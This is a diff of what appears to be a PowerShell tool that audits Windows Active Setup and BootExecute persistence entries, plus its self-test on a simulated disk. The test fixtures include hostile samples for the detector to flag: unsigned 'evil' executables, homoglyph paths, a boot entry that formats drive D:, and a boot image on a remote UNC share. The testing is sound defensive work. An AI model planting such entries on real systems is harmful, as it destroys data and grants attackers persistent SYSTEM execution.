+            if ($x.Sev -ne 'OK') { $sev = Get-MaxSev $sev $x.Sev; $hits.Add(@{ Key = (Join-WinPath ([string]$r.Root) ([string]$e.Key)); KeyName = [string]$e.Key; Root = [string]$r.Root; File = [string]$x.File }) }
+            else { $tiers[[string]$x.Tier] = [int]$tiers[[string]$x.Tier] + 1 }
         }
-        if ($seen -gt $script:MaxEntries) {
-            $lines.Add(("[WARNING] Active Setup check NOT performed for {0} StubPath command(s) under {1}: only the first {2} were graded, and no Windows holds that many (T1547.014)." -f ($seen - $script:MaxEntries), $r.Root, $script:MaxEntries))
+        $more = ($seen - [Math]::Min($seen, $script:MaxEntries)) + [int]$r.More
+        if ($more -gt 0) {
+            $lines.Add(("[WARNING] Active Setup check NOT performed for {0} component(s) under {1}: only the first {2} StubPath commands were graded, and no Windows holds that many (T1547.014)." -f $more, $r.Root, $script:MaxEntries))
             $gap = 'WARNING'
         }
     }
-    if ($sev -eq 'OK' -and $gap -eq 'OK') { $lines.Add("[OK] Active Setup: $n StubPath command(s) graded, none suspicious.") }
+    $cp = Get-CodePointNote @($lines.ToArray())
+    if ($cp.Length -gt 0) { $lines.Add($cp) }
+    if ($sev -eq 'OK' -and $gap -eq 'OK') {
+        if ($n -eq 0) { $lines.Add("[INFO] Active Setup: no StubPath command was found. Windows normally keeps several; nothing runs from here.") }
+        else { $lines.Add("[OK] Active Setup: $n StubPath command(s) graded, none raised -- $($tiers.known) known to Windows, Edge or Chrome, $($tiers.listed) listed and not cleared (the [INFO] lines above), $($tiers.off) switched off.") }
+    }
     return @{ Lines = @($lines.ToArray()); Sev = $sev; Gap = $gap; Hits = @($hits.ToArray()) }
 }
 
 if ($SelfTest) {
     $fails = 0
+    $script:quiet = $false
+    $script:ran = 0
     function T { param([string]$N, [bool]$Ok, [string]$Got)
-        if ($Ok) { Write-Output "[OK]   $N" } else { Write-Output "[FAIL] $N$(if ($Got) { ": $Got" })"; $script:fails++ }
+        $script:ran++
+        if ($Ok) { if (-not $script:quiet) { Write-Output "[OK]   $N" } }
+        else { Write-Output "[FAIL] $(if ($script:quiet) { '(Turkish regional format) ' })$N$(if ($Got) { ": $Got" })"; $script:fails++ }
     }
     # The cases name C:\Windows; %SystemRoot% and %APPDATA% in a StubPath are
     # expanded from the environment, which pwsh on Linux lacks. Restored
     # before leaving.
-    $savedSR = $env:SystemRoot; $savedAD = $env:APPDATA
+    $savedSR = $env:SystemRoot; $savedAD = $env:APPDATA; $savedPV = $env:DZ_BAS_LONG
     $env:SystemRoot = 'C:\Windows'
     $env:APPDATA = 'C:\Users\me\AppData\Roaming'
+    $env:DZ_BAS_LONG = ('y' * 600)
     $SR = 'C:\Windows'
     $guid = '{11111111-2222-3333-4444-555555555555}'
+    $K = [string][char]0x212A; $DOTI = [string][char]0x0130; $SHY = [string][char]0xAD; $ZW = [string][char]0x200B; $NBSP = [string][char]0xA0
 
     # THE PRETEND DISK. A file exists only if it is listed here; the probe's
-    # answer for anything else is "absent". Every path the graders open, and
-    # every name they look up on the search path, is recorded, so the test
-    # can show that a network path, a device or a stream never was.
-    $script:disk = @{}
-    $script:onPath = @{}
+    # answer for anything else is "absent". Names are matched by character
+    # code with A-Z folded, like the graders do, so a look-alike letter is
+    # another file. Every path the graders open, and every name they look up
+    # on the search path, is recorded.
+    $script:disk = New-Object 'System.Collections.Generic.Dictionary[string,object]' ([StringComparer]::Ordinal)
+    $script:onPath = New-Object 'System.Collections.Generic.Dictionary[string,object]' ([StringComparer]::Ordinal)
     $script:opened = New-Object System.Collections.Generic.List[string]
     $script:asked = New-Object System.Collections.Generic.List[string]
     function Add-File {
-        param([string]$Path, [string]$Kind = 'ms', [string]$Real = '', [string]$Orig = '')
-        $leaf = (($(if ($Real) { $Real } else { $Path })) -split '\\')[-1]
-        $f = @{ State = 'signed'; CN = 'Microsoft Windows'; Microsoft = $true; OriginalName = $leaf; Pe = $true }
-        if ($Kind -eq 'mscorp')   { $f = @{ State = 'signed'; CN = 'Microsoft Corporation'; Microsoft = $true; OriginalName = $leaf; Pe = $true } }
-        if ($Kind -eq 'vendor')   { $f = @{ State = 'signed'; CN = 'Example Vendor Ltd'; Microsoft = $false; Pe = $true } }
-        if ($Kind -eq 'google')   { $f = @{ State = 'signed'; CN = 'Google LLC'; Microsoft = $false; Pe = $true } }
-        if ($Kind -eq 'gen')      { $f = @{ State = 'signed'; CN = 'Gen Digital Inc.'; Microsoft = $false; Pe = $true } }
-        if ($Kind -eq 'unsigned') { $f = @{ State = 'unsigned'; Status = 'NotSigned'; Pe = $true } }
-        if ($Kind -eq 'data')     { $f = @{ State = 'unsigned'; Status = 'UnknownError'; Pe = $false } }
-        if ($Kind -eq 'unread')   { $f = @{ State = 'unread'; Why = 'Access to the path is denied.' } }
-        if ($Kind -eq 'dir')      { $f = @{ State = 'dir' } }
-        if ($Kind -eq 'link')     { $f = @{ State = 'reparse'; Link = $Path } }
+        param([string]$Path, [string]$Kind = 'ms', [string]$Real = '', [string]$Orig = '*')
+        $leaf = (($(if ($Real) { $Real } else { $Path })) -csplit '\\')[-1]
+        $f = @{ State = 'signed'; CN = 'Microsoft Windows'; OriginalName = $leaf }
+        if ($Kind -eq 'mscorp')     { $f = @{ State = 'signed'; CN = 'Microsoft Corporation'; OriginalName = $leaf } }
+        if ($Kind -eq 'mshw')       { $f = @{ State = 'signed'; CN = 'Microsoft Windows Hardware Compatibility Publisher'; OriginalName = $leaf } }
+        if ($Kind -eq 'vendor')     { $f = @{ State = 'signed'; CN = 'Example Vendor Ltd'; OriginalName = '' } }
+        if ($Kind -eq 'google')     { $f = @{ State = 'signed'; CN = 'Google LLC'; OriginalName = '' } }
+        if ($Kind -eq 'gen')        { $f = @{ State = 'signed'; CN = 'Gen Digital Inc.'; OriginalName = '' } }
+        if ($Kind -eq 'unsigned')   { $f = @{ State = 'unsigned'; Status = 'NotSigned' } }
+        if ($Kind -eq 'data')       { $f = @{ State = 'unsigned'; Status = 'UnknownError' } }
+        if ($Kind -eq 'unread')     { $f = @{ State = 'unread'; Why = 'Access to the path is denied.' } }
+        if ($Kind -eq 'unverified') { $f = @{ State = 'unverified'; Why = 'The signature service did not answer.' } }
+        if ($Kind -eq 'dir')        { $f = @{ State = 'dir' } }
+        if ($Kind -eq 'link')       { $f = @{ State = 'reparse'; Link = $Path } }
         if ($Real) { $f.RealPath = $Real }
-        if ($Orig) { $f.OriginalName = $Orig }
-        $script:disk[$Path.ToLowerInvariant()] = $f
+        if ($Orig -cne '*') { $f.OriginalName = $Orig }
+        $script:disk[(Get-AsciiFold $Path)] = $f
     }
-    $probe = {
+    function Remove-File { param([string]$Path) [void]$script:disk.Remove((Get-AsciiFold $Path)) }
+    # Folders the pretend disk also knows under a short name. Like the real
+    # reader, the probe answers with the path as the disk names it -- for a
+    # file that is there and for one that is not.
+    $script:shortNames = @(@('c:\progra~1', 'C:\Program Files'), @('c:\progra~3', 'C:\ProgramData'), @('c:\users\publik', 'C:\Users\Public'), @('c:\users\victim\downlo~1', 'C:\Users\victim\Downloads'))
+    $script:baseProbe = {
         param([string]$p)
         [void]$script:opened.Add($p)
-        $f = $script:disk[$p.ToLowerInvariant()]
-        if ($f) { return $f }
+        $k = Get-AsciiFold $p
+        $real = ''
+        foreach ($sn in $script:shortNames) {
+            if ((Test-Starts $k ([string]$sn[0] + '\'))) { $real = [string]$sn[1] + $p.Substring(([string]$sn[0]).Length) }
+        }
+        if ($script:disk.ContainsKey($k)) {
+            $f = $script:disk[$k]
+            if ($real.Length -gt 0 -and -not $f.ContainsKey('RealPath')) { $f = $f.Clone(); $f.RealPath = $real }
+            return $f
+        }
+        if ($real.Length -gt 0) { return @{ State = 'absent'; RealPath = $real } }
         return @{ State = 'absent' }
     }
-    $dk = { param([string]$l) if ($l -ieq 'C' -or $l -ieq 'D') { 'Fixed' } elseif ($l -ieq 'Z') { 'Network' } elseif ($l -ieq 'E') { 'Removable' } else { 'NoRootDirectory' } }
+    $dk = { param([string]$l) if ($l -ceq 'C' -or $l -ceq 'c' -or $l -ceq 'D') { 'Fixed' } elseif ($l -ceq 'Z') { 'Network' } elseif ($l -ceq 'E') { 'Removable' } else { 'NoRootDirectory' } }
     # The search path: System32, the Windows folder, then whatever a case put
     # on PATH.
     $which = {
         param([string]$n)
         [void]$script:asked.Add($n)
         foreach ($d in 'C:\Windows\System32', 'C:\Windows') {
-            $c = ($d + '\' + $n).ToLowerInvariant()
-            if ($script:disk.ContainsKey($c) -and $script:disk[$c].State -ne 'dir') { return ($d + '\' + $n) }
+            $c = Get-AsciiFold ($d + '\' + $n)
+            if ($script:disk.ContainsKey($c) -and $script:disk[$c].State -cne 'dir') { return ($d + '\' + $n) }
         }
-        if ($script:onPath.ContainsKey($n.ToLowerInvariant())) { return [string]$script:onPath[$n.ToLowerInvariant()] }
+        $k = Get-AsciiFold $n
+        if ($script:onPath.ContainsKey($k)) { return [string]$script:onPath[$k] }
         return ''
     }
     Add-File 'C:\Windows' 'dir'
     foreach ($n in 'rundll32.exe', 'regsvr32.exe', 'cmd.exe', 'wscript.exe', 'cscript.exe', 'mshta.exe', 'msiexec.exe', 'pcalua.exe',
                    'forfiles.exe', 'conhost.exe', 'notepad.exe', 'ie4uinit.exe', 'unregmp2.exe', 'reg.exe', 'xcopy.exe', 'sdnative.exe',
-                   'autofmt.exe', 'poqexec.exe', 'shell32.dll', 'url.dll', 'iesetup.dll', 'mscories.dll', 'themeui.dll', 'advpack.dll',
-                   'pcwutl.dll', 'iedkcs32.dll') { Add-File ('C:\Windows\System32\' + $n) }
-    foreach ($n in 'rundll32.exe', 'mscories.dll', 'cmd.exe', 'ie4uinit.exe') { Add-File ('C:\Windows\SysWOW64\' + $n) }
+                   'autochk.exe', 'autofmt.exe', 'poqexec.exe', 'shell32.dll', 'url.dll', 'iesetup.dll', 'mscories.dll', 'themeui.dll', 'advpack.dll',
+                   'pcwutl.dll', 'iedkcs32.dll', 'scrobj.dll') { Add-File ('C:\Windows\System32\' + $n) }
+    foreach ($n in 'rundll32.exe', 'mscories.dll', 'cmd.exe') { Add-File ('C:\Windows\SysWOW64\' + $n) }
+    Add-File 'C:\Windows\SysWOW64\ie4uinit.exe' 'ms' '' ''
+    Add-File 'C:\Windows\SysWOW64\iesetup.dll' 'mshw'
+    Add-File 'C:\Windows\SysWOW64\iedkcs32.dll' 'ms' '' ''
+    # Built-in names as Windows reports them (MEASURED on the runner): with
+    # the .MUI of a language file, in another case.
+    Add-File 'C:\Windows\System32\rundll32.exe' 'ms' '' 'RUNDLL32.EXE.MUI'
+    Add-File 'C:\Windows\System32\ie4uinit.exe' 'ms' '' 'IE4UINIT.EXE.MUI'
+    Add-File 'C:\Windows\System32\cmd.exe' 'ms' '' 'Cmd.Exe.MUI'
+    Add-File 'C:\Windows\System32\iesetup.dll' 'ms' '' 'iesetup.dll.mui'
     Add-File 'C:\Windows\SysWOW64\unregmp2.exe' 'ms' '' 'pcalua.exe'
     Add-File 'C:\Windows\System32\OpenSSH\ssh.exe'
     Add-File 'C:\Windows\System32\run.cmd' 'data'
     Add-File 'C:\Windows\System32\ie4uinit.com' 'unsigned'
+    Add-File 'C:\Windows\System32\noname.exe' 'ms' '' ''
+    Add-File 'C:\Windows\System32\hwdriver.dll' 'mshw'
     Add-File 'C:\Windows\Help\unregmp2.exe'
+    Add-File 'C:\Windows\Tasks\notepad.exe'
     Add-File 'C:\Program Files\Windows Defender\MpCmdRun.exe' 'mscorp'
     Add-File 'C:\Program Files\Internet Explorer\iexplore.exe' 'mscorp'
     Add-File 'C:\Program Files\OpenSSH\ssh.exe' 'mscorp'
@@ -1417,520 +1953,1079 @@ if ($SelfTest) {
     Add-File 'C:\Windows\System32\aswBoot.exe' 'gen'
     Add-File 'C:\Windows\System32\agent.exe' 'unsigned'
     Add-File 'C:\Windows\System32\evilnat.exe' 'unsigned'
+    Add-File 'C:\Windows\System32\slow.exe' 'unverified'
+    Add-File 'C:\Windows\System32\locked.exe' 'unread'
     Add-File 'C:\Program Files\Windows Mail\WinMail.exe'
     Add-File 'C:\Program Files (x86)\Microsoft\Edge\Application\158.0.4370.33\Installer\setup.exe' 'mscorp'
-    Add-File 'C:\Program Files\Google\Chrome\Application\158.0.8127.89\Installer\chrmstp.exe' 'google' '' 'setup.exe'
+    Add-File 'C:\Program Files (x86)\Microsoft\Edge\Application\9.9.9.9\Installer\setup.exe' 'mscorp' '' 'MpCmdRun.exe'
+    Add-File 'C:\Program Files\Acme\Tools\setup.exe' 'mscorp'
+    Add-File 'C:\Program Files\Acme\WinMail.exe'
+    Add-File 'C:\Program Files\Google\Chrome\Application\158.0.8127.89\Installer\chrmstp.exe' 'google'
+    Add-File 'C:\Program Files\Google\Chrome\Application\1.0\Installer\chrmstp.exe' 'google' '' 'GoogleUpdate.exe'
     Add-File 'C:\Program Files\Google\Chrome\Application\9.9\Installer\chrmstp.exe' 'vendor'
+    Add-File 'C:\Program Files\Acme\chrmstp.exe' 'google'
     Add-File 'C:\Program Files\Python312\python.exe' 'vendor'
+    Add-File 'C:\Program Files\Acme\helperpy.exe' 'vendor' '' 'python.exe'
+    Add-File 'C:\Program Files (x86)\AutoIt3\AutoIt3.exe' 'vendor'
     Add-File 'C:\Program Files\Vendor\app.exe' 'vendor'
     Add-File 'C:\Program Files\Vendor\locked.exe' 'unread'
+    Add-File 'C:\Program Files\Vendor\slow.exe' 'unverified'
+    Add-File 'C:\Program Files\Vendor\signed.msi' 'vendor'
+    Add-File 'C:\Program Files\Vendor\signed.dll' 'vendor'
+    Add-File 'C:\Program Files\Vendor\iesetup.dll' 'vendor'
+    Add-File 'C:\Program Files\Vendor\iedkcs32.dll' 'vendor'
+    Add-File 'C:\Program Files\Vendor\shell32.dll' 'vendor'
+    Add-File 'C:\Program Files\Vendor\dir.dll' 'dir'
+    Add-File 'C:\Program Files\Vendor\locked.dll' 'unread'
+    Add-File 'C:\Program Files\Vendor\sub' 'dir'
     Add-File 'C:\Program Files\A  B\x.exe' 'vendor'
     Add-File 'C:\Program Files\Common Files\Acme\cache.dat' 'unsigned'
     Add-File 'C:\Program Files\Acme\ie4uinit.exe'
     Add-File 'C:\Program Files\Acme\helper.exe' 'ms' '' 'Cmd.Exe'
+    Add-File 'C:\Program Files\Acme\helper.dll' 'ms' '' 'scrobj.dll'
     Add-File 'C:\Program Files\Acme\evil.dll' 'unsigned'
+    Add-File 'C:\Program Files\Acme\lib' 'vendor'
+    Add-File 'C:\Program Files\Acme\lib.dll' 'unsigned'
     Add-File 'C:\Program Files\Acme\tool -x.exe' 'unsigned'
+    Add-File 'C:\Program Files\Acme\noext' 'unsigned'
     Add-File 'C:\Program Files\Acme.v2\evil.exe' 'unsigned'
     Add-File 'C:\Program Files\Trail\gone.exe \x.exe' 'unread'
+    Add-File 'C:\Program Files\Slashed' 'dir'
+    Add-File 'C:\Windows\System32\wbem\ie4uinit.exe'
+    Add-File 'C:\Program Files (x86)\Microsoft\Edge\Application\8.8.8.8\Installer\setup.exe' 'mscorp' '' ''
+    Add-File 'C:\Program Files\Acme\vcmd.exe' 'vendor' '' 'cmd.exe'
+    Add-File 'C:\ProgramData\Acme\noext2' 'unsigned'
+    Add-File 'C:\Users\Public\odd.exe' 'vendor' 'C:\Users\.\Public\odd.exe'
+    Add-File 'C:\Program Files\Slashed\s.exe' 'unsigned'
     Add-File 'C:\Program Files\LinkDir\tool.exe' 'link'
+    Add-File 'C:\Program Files\LinkDir\x.dll' 'link'
     foreach ($n in 'evil.exe', 'evil.dll', 'x.vbs', 'x.bat', 'x.hta', 'x.msi', 'evil.js', 'x.cpl', 'evil.pyw', 'payload.dat') { Add-File ('C:\ProgramData\Acme\' + $n) 'unsigned' }
     Add-File 'C:\ProgramData\Acme\evil.xml' 'data'
     Add-File 'C:\ProgramData\Acme\evil.dat' 'data'
     Add-File 'C:\ProgramData\Acme\ie4uinit.exe'
     Add-File 'C:\ProgramData\Acme\native.exe'
+    Add-File 'C:\ProgramData\Acme\cmd.exe' 'vendor'
     Add-File 'C:\ProgramData\Vendor\agent.exe' 'unsigned'
     Add-File 'C:\ProgramData\Vendor\cfg.xml' 'data'
     Add-File 'C:\ProgramData\Vendor\signed.msi' 'vendor'
     Add-File 'C:\ProgramData\Vendor\signed.dll' 'vendor'
     Add-File 'C:\ProgramData\Vendor\signedtool.exe' 'vendor'
-    Add-File 'C:\Program Files\Vendor\signed.msi' 'vendor'
-    Add-File 'C:\Program Files\Vendor\iesetup.dll' 'vendor'
     Add-File 'D:\Tools\Vendor\app.exe' 'vendor'
     Add-File 'C:\Users\Public\tool.exe' 'vendor'
     Add-File 'C:\Users\victim\DOWNLO~1\tool.exe' 'vendor' 'C:\Users\victim\Downloads\tool.exe'
     Add-File 'C:\Users\victim\DOWNLO~1\x.dll' 'vendor' 'C:\Users\victim\Downloads\x.dll'
-    Add-File 'C:\Users\victim\DOWNLO~1\data.bin' 'data' 'C:\Users\victim\Downloads\data.bin'
     Add-File 'C:\Users\me\AppData\Roaming\Vendor\app.exe' 'vendor'
     Add-File 'C:\Users\me\AppData\Roaming\Vendor\x.dll' 'vendor'
+    Add-File 'C:\PROGRA~1\Windows Mail\WinMail.exe' 'ms' 'C:\Program Files\Windows Mail\WinMail.exe'
+    # Look-alike files: another folder or file than the one they resemble.
+    Add-File ('C:\W' + $DOTI + 'ndows\System32\ie4uinit.exe')
+    Add-File ('C:\Program F' + $DOTI + 'les\Vendor\app.exe') 'vendor'
+    Add-File ('C:\Program Files\Vendor\' + $SHY + '.exe') 'unsigned'
+    Add-File ('C:\Windows\System32\ie' + $SHY + 'setup.dll') 'vendor'
+    Add-File ('C:\Program Files\Vendor\app' + $NBSP + '.exe') 'unsigned'
 
-    function StubCase { param([string]$Stub, [string]$Inst = '1', [string]$Kind = 'String')
-        return (Get-StubVerdict -Component 'dz' -Stub $Stub -IsInstalled $Inst -Kind $Kind -Probe $probe -DriveKind $dk -Which $which -SystemRoot $SR -SystemDrive 'C:')
+    function StubCase { param([string]$Stub, [string]$Inst = '1', [string]$Kind = 'String', [string]$Root = 'C:\Windows')
+        return (Get-StubVerdict -Component 'dz' -Stub $Stub -IsInstalled $Inst -Kind $Kind -Probe $script:baseProbe -DriveKind $dk -Which $which -SystemRoot $Root -SystemDrive 'C:')
     }
     function BootCase { param([hashtable]$Reads)
-        return (Get-BootReport -Reads $Reads -Probe $probe -DriveKind $dk -KeyLabel 'SM' -SystemRoot $SR)
+        return (Get-BootReport -Reads $Reads -Probe $script:baseProbe -DriveKind $dk -KeyLabel 'SM' -SystemRoot $SR)
     }
     function BootOne { param([string]$Entry, [string]$Value = 'BootExecute')
-        return (BootCase @{ $Value = @{ State = 'present'; Value = @('autocheck autochk *', $Entry); Kind = 'MultiString'; Error = '' } })
+        $r = @{ BootExecute = @{ State = 'present'; Value = @('autocheck autochk *'); Kind = 'MultiString'; Error = '' } }
+        if ($Value -ceq 'BootExecute') { $r.BootExecute.Value = @('autocheck autochk *', $Entry) } else { $r[$Value] = @{ State = 'present'; Value = @($Entry); Kind = 'MultiString'; Error = '' } }
+        return (BootCase $r)
+    }
+    function Show { param([string]$s) return (Get-CleanText $s) }
+
+    # THE TABLES. Run twice: as the machine is, and under a Turkish regional
+    # format, where I and i are different letters to every language-aware
+    # comparison. The second pass prints only failures.
+    function Invoke-Cases {
+        # ---- BootExecute: Windows' own entries (benign twins, verbatim) ----
+        # 'autocheck autochk /q /v *' is the CI runner's own value (2026-11-26).
+        foreach ($e in @('autocheck autochk *', 'Autocheck Autochk *', 'AUTOCHECK AUTOCHK /Q /V *', 'autocheck autochk /q /v *', 'autocheck autochk /k:C *',
+                         'autocheck autochk /k:C /k:D *', 'autocheck autochk /p \??\C:', 'autocheck autochk /m \??\Volume{0b1e2c3d-0000-4000-8000-123456789abc}', 'autochk *', "autocheck`tautochk *")) {
+            $b = BootCase @{ BootExecute = @{ State = 'present'; Value = @($e); Kind = 'MultiString' } }
+            T "BootExecute '$(Show $e)' is Windows' own disk check: [OK], the all-clear, nothing raised" ($b.Sev -eq 'OK' -and $b.Gap -eq 'OK' -and @($b.Lines).Count -eq 2 -and $b.Lines[0] -clike '`[OK`] BootExecute: *the stock entry)' -and $b.Lines[1] -clike '`[OK`] BootExecute and its sibling values hold only*(1 graded).') ($b.Lines -join ' | ')
+        }
+        foreach ($e in @('autocheck autochk * evil', ('autocheck autochk' + $NBSP + '/k'), ('autocheck autoch' + $K + ' *'), ('autochec' + $K + ' autochk *'), 'autocheck autochk /k:C:\Users\Public\evil.exe *')) {
+            T "not the stock entry: '$(Show $e)'" (-not (Test-AutochkEntry $e)) ''
+            $b = BootCase @{ BootExecute = @{ State = 'present'; Value = @($e); Kind = 'MultiString' } }
+            T "and it is raised, with no all-clear: '$(Show $e)'" ($b.Sev -ne 'OK' -and ($b.Lines -join ' ') -cnotmatch 'hold only') ($b.Lines -join ' | ')
+        }
+        T 'the native image is System32\<name>.exe' (Test-Same (Get-NativeImagePath 'autocheck evilnat /x' -SystemRoot $SR) 'C:\Windows\System32\evilnat.exe') (Get-NativeImagePath 'autocheck evilnat /x' -SystemRoot $SR)
+        T 'the async and debug keywords are not the program, in any case' ((Test-Same (Get-NativeImagePath 'ASYNC evilnat' -SystemRoot $SR) 'C:\Windows\System32\evilnat.exe') -and (Test-Same (Get-NativeImagePath 'debug AutoCheck evilnat' -SystemRoot $SR) 'C:\Windows\System32\evilnat.exe')) (Get-NativeImagePath 'ASYNC evilnat' -SystemRoot $SR)
+        T 'a \??\ path names the file itself' (Test-Same (Get-NativeImagePath 'autocheck \??\C:\Users\Public\x.exe' -SystemRoot $SR) 'C:\Users\Public\x.exe') ''
+        T 'a \SystemRoot\ native path resolves under the Windows folder' (Test-Same (Get-NativeImagePath 'autocheck \SYSTEMROOT\System32\evilnat.exe' -SystemRoot $SR) 'C:\Windows\System32\evilnat.exe') (Get-NativeImagePath 'autocheck \SYSTEMROOT\System32\evilnat.exe' -SystemRoot $SR)
+        T "'..' is collapsed: a name that climbs out of System32 is not in it" (Test-Same (Get-NativeImagePath 'autocheck ..\..\ProgramData\Acme\native' -SystemRoot $SR) 'C:\ProgramData\Acme\native.exe') (Get-NativeImagePath 'autocheck ..\..\ProgramData\Acme\native' -SystemRoot $SR)
+        T 'another native path is kept as it is, never read as a name in System32' ((Test-Same (Get-NativeImagePath 'autocheck \Device\HarddiskVolume3\x.exe' -SystemRoot $SR) '\Device\HarddiskVolume3\x.exe') -and (Test-Same (Get-NativeImagePath 'autocheck \??\UNC\203.0.113.7\share\boot.exe' -SystemRoot $SR) '\\203.0.113.7\share\boot.exe')) (Get-NativeImagePath 'autocheck \??\UNC\203.0.113.7\share\boot.exe' -SystemRoot $SR)
+
+        # The stock entry runs autochk.exe: that file is looked at too.
+        Add-File 'C:\Windows\System32\autochk.exe' 'unsigned'
+        $b = BootCase @{ BootExecute = @{ State = 'present'; Value = @('autocheck autochk *'); Kind = 'MultiString' } }
+        T 'the stock entry with an autochk.exe that is not validly signed is CRITICAL, never [OK]' ($b.Sev -eq 'CRITICAL' -and ($b.Lines -join ' ') -cmatch 'is the stock disk-check entry, but the program it runs before Windows starts \(C:\\Windows\\System32\\autochk\.exe\) is not validly signed' -and ($b.Lines -join ' ') -cnotmatch '\[OK\]') ($b.Lines -join ' | ')
+        Add-File 'C:\Windows\System32\autochk.exe' 'vendor'
+        $b = BootCase @{ BootExecute = @{ State = 'present'; Value = @('autocheck autochk *'); Kind = 'MultiString' } }
+        T 'the stock entry with an autochk.exe signed by someone else is CRITICAL' ($b.Sev -eq 'CRITICAL' -and ($b.Lines -join ' ') -cmatch 'is signed by Example Vendor Ltd, not by Microsoft') ($b.Lines -join ' | ')
+        Add-File 'C:\Windows\System32\autochk.exe' 'mshw'
+        $b = BootCase @{ BootExecute = @{ State = 'present'; Value = @('autocheck autochk *'); Kind = 'MultiString' } }
+        T "a signer whose name only BEGINS with Microsoft (the hardware-compatibility publisher signs other vendors' code) is not Microsoft" ($b.Sev -eq 'CRITICAL' -and ($b.Lines -join ' ') -cmatch 'not by Microsoft') ($b.Lines -join ' | ')
+        Add-File 'C:\Windows\System32\autochk.exe' 'ms' '' 'AUTOFMT.EXE.MUI'
+        $b = BootCase @{ BootExecute = @{ State = 'present'; Value = @('autocheck autochk *'); Kind = 'MultiString' } }
+        T "another Microsoft native tool copied over autochk.exe is a WARNING under the stock entry, never [OK]" ($b.Sev -eq 'WARNING' -and ($b.Lines -join ' ') -cmatch "was built as 'autofmt\.exe', not as autochk\.exe" -and ($b.Lines -join ' ') -cnotmatch '\[OK\]') ($b.Lines -join ' | ')
+        Add-File 'C:\Windows\System32\autochk.exe' 'ms' '' ''
+        $b = BootCase @{ BootExecute = @{ State = 'present'; Value = @('autocheck autochk *'); Kind = 'MultiString' } }
+        T 'an autochk.exe that carries no built-in name is accepted (what it reports is recalled, not measured)' ($b.Sev -eq 'OK' -and ($b.Lines -join ' ') -cmatch '\[OK\] BootExecute: autocheck autochk \*') ($b.Lines -join ' | ')
+        Add-File 'C:\Windows\System32\autochk.exe' 'unverified'
+        $b = BootCase @{ BootExecute = @{ State = 'present'; Value = @('autocheck autochk *'); Kind = 'MultiString' } }
+        T 'the stock entry with an autochk.exe whose signature could not be verified is a WARNING, never [OK]' ($b.Sev -eq 'WARNING' -and ($b.Lines -join ' ') -cmatch 'could not be verified' -and ($b.Lines -join ' ') -cnotmatch '\[OK\]') ($b.Lines -join ' | ')
+        Remove-File 'C:\Windows\System32\autochk.exe'
+        $b = BootCase @{ BootExecute = @{ State = 'present'; Value = @('autocheck autochk *'); Kind = 'MultiString' } }
+        T 'the stock entry with no autochk.exe on disk is a WARNING' ($b.Sev -eq 'WARNING' -and ($b.Lines -join ' ') -cmatch 'autochk\.exe is not on disk') ($b.Lines -join ' | ')
+        Add-File 'C:\Windows\System32\autochk.exe'
+
+        $b = BootOne 'autocheck evilnat'; $t = $b.Lines -join "`n"
+        T 'an unsigned native program added beside autochk is CRITICAL, named with its image' ($b.Sev -eq 'CRITICAL' -and $b.Gap -eq 'OK' -and $t -cmatch "(?m)^\[CRITICAL\] BootExecute entry 'autocheck evilnat' runs C:\\Windows\\System32\\evilnat\.exe before Windows starts, as SYSTEM, and it is not validly signed") $t
+        $b = BootOne 'async evilnat'
+        T "hostile boot: 'async evilnat' is graded as evilnat (CRITICAL), the keyword is not the program" ($b.Sev -eq 'CRITICAL' -and ($b.Lines -join ' ') -cmatch 'runs C:\\Windows\\System32\\evilnat\.exe before Windows starts') ($b.Lines -join ' | ')
+        $b = BootOne 'autocheck \??\C:\Users\Public\x.exe'
+        T 'a native program in C:\Users\Public is CRITICAL from a staging path' ($b.Sev -eq 'CRITICAL' -and ($b.Lines -join ' ') -cmatch 'from a staging path') ($b.Lines -join ' | ')
+        $b = BootOne 'autocheck \??\C:\Users\victim\DOWNLO~1\tool.exe'
+        T 'a native program whose REAL path is a staging folder (a short name hid it) is CRITICAL' ($b.Sev -eq 'CRITICAL' -and ($b.Lines -join ' ') -cmatch 'from a staging path \(C:\\Users\\victim\\Downloads\\tool\.exe\)') ($b.Lines -join ' | ')
+        $b = BootOne 'autocheck aswBoot.exe /A:"*" /L:"enu"'
+        T 'a validly signed antivirus boot-time scanner is a WARNING naming its signer' ($b.Sev -eq 'WARNING' -and ($b.Lines -join ' ') -cmatch '-- signed by Gen Digital Inc\.\. Antivirus boot-time scanners register here') ($b.Lines -join ' | ')
+        $b = BootOne 'autocheck autofmt \??\D: /FS:NTFS /Q'; $t = $b.Lines -join "`n"
+        T "hostile boot: Microsoft's own autofmt told to format a volume is a WARNING, never INFO and never the all-clear" ($b.Sev -eq 'WARNING' -and $t -cmatch "(?m)^\[WARNING\] BootExecute entry 'autocheck autofmt .* runs C:\\Windows\\System32\\autofmt\.exe before Windows starts, as SYSTEM -- signed by Microsoft Windows, but it is not the disk check" -and $t -cnotmatch 'hold only') $t
+        T 'and the line never tells the reader to restart: a restart is when the entry runs' ($t -cmatch 'do not restart before you have read the whole entry' -and $t -cnotmatch 'restart, then run the audit again') $t
+        $b = BootOne 'sdnative /boot'
+        T 'any other Microsoft-signed System32 native program is a WARNING too, with the same do-not-restart wording' ($b.Sev -eq 'WARNING' -and ($b.Lines -join ' ') -cmatch 'sdnative\.exe before Windows starts, as SYSTEM -- signed by Microsoft Windows, but it is not the disk check\. It runs at the NEXT START') ($b.Lines -join ' | ')
+        $b = BootOne 'C:\Windows\System32\poqexec.exe /display_progress \SystemRoot\WinSxS\pending.xml' 'SetupExecute'
+        T "Windows servicing's own entry, by its exact form in SetupExecute, is a WARNING that explains the pending update" ($b.Sev -eq 'WARNING' -and ($b.Lines -join ' ') -cmatch "\[WARNING\] SetupExecute entry .* runs C:\\Windows\\System32\\poqexec\.exe .* This is the entry Windows servicing leaves while an update waits for a restart\. If Windows Update says a restart is pending") ($b.Lines -join ' | ')
+        foreach ($pq in @(@('C:\Windows\System32\poqexec.exe /display_progress \??\C:\ProgramData\Acme\evil.xml', 'SetupExecute'), @('C:\Windows\System32\poqexec.exe /display_progress \SystemRoot\WinSxS\pending.xml', 'BootExecute'))) {
+            $b = BootOne $pq[0] $pq[1]
+            T "poqexec in another form or another value gets no servicing explanation: $($pq[1]) '$($pq[0])'" ($b.Sev -eq 'WARNING' -and ($b.Lines -join ' ') -cmatch 'do not restart before you have read' -and ($b.Lines -join ' ') -cnotmatch 'Windows servicing leaves') ($b.Lines -join ' | ')
+        }
+        $b = BootOne 'autocheck ..\..\ProgramData\Acme\native'
